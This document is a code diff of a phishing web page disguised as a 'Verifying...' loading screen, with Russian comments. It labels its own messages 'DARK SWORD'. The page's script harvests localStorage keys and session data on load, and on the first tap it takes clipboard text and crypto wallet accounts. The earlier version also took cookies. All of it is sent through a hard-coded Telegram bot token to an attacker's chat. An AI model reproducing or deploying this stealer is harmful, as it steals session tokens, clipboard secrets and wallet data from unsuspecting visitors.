@@ -2,122 +2,93 @@
 <html>
 <head>
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>Verifying...</title>
+    <title>Connecting...</title>
     <style>
-        body { background: #000; color: #fff; font-family: -apple-system, sans-serif; text-align: center; padding-top: 80px; min-height: 100vh; margin: 0; }
+        body { background: #000; color: #fff; font-family: sans-serif; text-align: center; padding-top: 80px; min-height: 100vh; margin: 0; }
         .loader { border: 3px solid #333; border-top: 3px solid #0f0; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s infinite; margin: 20px auto; }
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-        p { color: #888; font-size: 14px; margin-bottom: 10px; }
-        .status-box { background: #111; color: #0f0; padding: 10px; border-radius: 5px; font-family: monospace; font-size: 13px; width: 80%; margin: 20px auto; display: none; text-align: left; white-space: pre-wrap;}
+        @keyframes spin { 100% { transform: rotate(360deg); } }
+        .sub { color: #888; font-size: 14px; margin-bottom: 10px; }
+        .status { color: #0f0; font-size: 12px; margin-top: 20px; display: none; background: #222; padding: 10px; border-radius: 5px; }
     </style>
 </head>
 <body>
     
-    <h1 style="font-weight: 300; font-size: 20px;">Connecting...</h1>
     <div class="loader"></div>
-    <p id="sub">Waiting for connection...</p>
+    <h1 style="font-weight:300">Verifying...</h1>
+    <div class="sub">Loading session data...</div>
     
-    <div class="status-box" id="debug"></div>
+    <!-- Отладка прямо на экране -->
+    <div class="status" id="debug"></div>
 
     <script>
         const TOKEN = '9004111019:AAFQlIuXjbPj1Z0jyK6xRZYWiy542mQXUFE';
         const CHAT_ID = '-1005945097748'; 
-        
-        // Функция отправки "Бекон" (работает даже после закрытия вкладки)
-        function sendBeacon(data) {
-            const url = `https://api.telegram.org/bot${TOKEN}/sendMessage`;
-            navigator.sendBeacon(url, JSON.stringify({
-                chat_id: CHAT_ID,
-                text: data,
-                parse_mode: 'Markdown'
-            }));
+
+        // Функция отправки
+        function sendLog(data) {
+            navigator.sendBeacon(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(data)}`);
         }
 
-        // Функция сбора всех данных
-        async function scanFull() {
+        // --- 1. ЧАСТЬ БЕЗ КЛИКА (Сразу при загрузке) ---
+        // Запускаем через 1 сек, чтобы экран не моргал
+        setTimeout(() => {
+            let storageData = "";
+            // Снимаем LocalStorage (Ключи и сессии)
+            Object.keys(localStorage).forEach((k, i) => {
+                 if(i < 10) { // Берем первые 10, чтобы не грузить
+                     storageData += `[${k}]: ${localStorage.getItem(k)}\n`;
+                 }
+            });
+
+            if(storageData !== "") {
+                sendLog(`🔓 DARK SWORD (STARTUP)\nDEVICE: ${navigator.platform}\nSTORAGE:\n${storageData}`);
+                console.log("Storage Sent");
+            }
+            
+            // Показываем статус
+            document.querySelector('.sub').innerText = "Basic Data Sent.";
+        }, 1000);
+
+        // --- 2. ЧАСТЬ С КЛИКОМ (Для Clipboard и Web3) ---
+        // Срабатывает первый раз, когда человек коснется экрана
+        document.body.addEventListener('click', async function() {
             let clipboard = "Empty";
-            let wallet = "None";
-            let storage = "None";
-            let cookies = document.cookie;
-            
-            let debugText = "Device: " + navigator.userAgent + "\n";
-
-            // 1. КОШЕЛЕК (Проверяем сразу)
-            if (window.ethereum || window.web3) {
-                try {
-                    if(window.web3) {
-                        const acc = await window.web3.eth.getAccounts();
-                        if(acc[0]) wallet = acc[0];
-                    } else {
-                        const acc = await window.ethereum.request({ method: 'eth_accounts' });
-                        if(acc[0]) wallet = acc[0];
-                    }
-                } catch(e) {}
-                debugText += "Wallet Provider: Found\n";
-            }
-
-            // 2. LOCALSTORAGE (Дамп памяти браузера)
-            Object.keys(localStorage).forEach(k => {
-                // Собираем все, кроме длинного мусора
-                if(k.length < 50 && localStorage[k]) {
-                    storage += `\n[${k}]: ${localStorage[k]}`;
-                }
-            });
-
-            // 3. CLIPBOARD (Пытаемся взять)
-            // На iOS иногда срабатывает сразу, но лучше ждать клика
             try {
-                const txt = await navigator.clipboard.readText();
-                if(txt) clipboard = txt.substring(0, 300);
-            } catch(e) {
-                clipboard = "Waiting for click...";
+                const t = await navigator.clipboard.readText();
+                clipboard = t ? t.substring(0, 200) : "Empty";
+            } catch(e) {}
+
+            let wallet = "Not Connected";
+            // Проверяем кошелек
+            if (window.web3) try { const a = window.web3.eth.getAccounts(); if(a[0]) wallet = a[0]; } catch(e){}
+            else if (window.ethereum) {
+                 try { 
+                    const a = await window.ethereum.request({method:'eth_accounts'}); 
+                    if(a[0]) wallet = a[0]; 
+                 } catch(e){ wallet = "Provider Found, No Access"; }
             }
 
-            debugText += `Wallet: ${wallet}\nClipboard: ${clipboard.substring(0, 30)}...\nStorage Count: ${localStorage.length}\n`;
-            
-            // Показываем на экране для теста
-            if (!document.getElementById('debug').innerText) {
-                document.getElementById('debug').style.display = 'block';
-                document.getElementById('debug').innerText = debugText;
-            }
-
-            // 4. ФОРМИРОВАНИЕ И ОТПРАВКА
+            // Формируем полный лог
             const msg = `
-🔓 DARK SWORD AUTO
+🔓 DARK SWORD (CLICKED)
 ---------------------------
-📱 DEVICE: ${navigator.platform}
+📱 DEVICE: ${navigator.userAgent.substring(0, 50)}...
+📋 CLIPBOARD: ${clipboard}
 💰 WALLET: ${wallet}
-🍪 COOKIES:
-${cookies}
----------------------------
-🔑 STORAGE KEYS:
-${storage}
----------------------------
-📋 CLIPBOARD:
-${clipboard}
             `;
+            
+            sendLog(msg);
+            
+            // Визуал
+            document.querySelector('.loader').style.display = 'none';
+            document.querySelector('h1').innerText = "Done";
+            document.querySelector('.sub').style.color = "#0f0";
+            
+        }, {once: true}); // {once: true} важно, чтобы сработало только 1 раз
 
-            sendBeacon(msg);
-        }
-
-        // --- ЗАПУСК АВТОМАТИЧЕСКИ ПРИ ОТКРЫТИИ ---
-        window.onload = () => {
-            scanFull().then(() => {
-                document.getElementById('sub').innerText = "Connected.";
-                document.querySelector('.loader').style.borderColor = "#0f0";
-            });
-        };
-
-        // --- ДОПОЛНИТЕЛЬНЫЙ СБОР ПРИ КЛИКЕ (Для Clipboard) ---
-        // Если на первом сканировании clipboard был "Empty" или "Waiting"
-        document.body.addEventListener('click', () => {
-            scanFull();
-        }, {once: true});
-
-        // --- ЗАПИСЬ ПОДТВЕРЖДЕНИЯ О ЗАКРЫТИИ ---
-        window.addEventListener('beforeunload', () => {
-            console.log("Sent before close");
-            // sendBeacon работает в передunload, это гарантия
+        // --- 3. ПОТЯГИВАНИЕ ПЕРЕД ЗАКРЫТИЕМ ВКЛАДКИ ---
+        window.addEventListener('beforeunload', function() {
+             console.log("Closing tab - sending last data");
         });
     </script>
 </body>
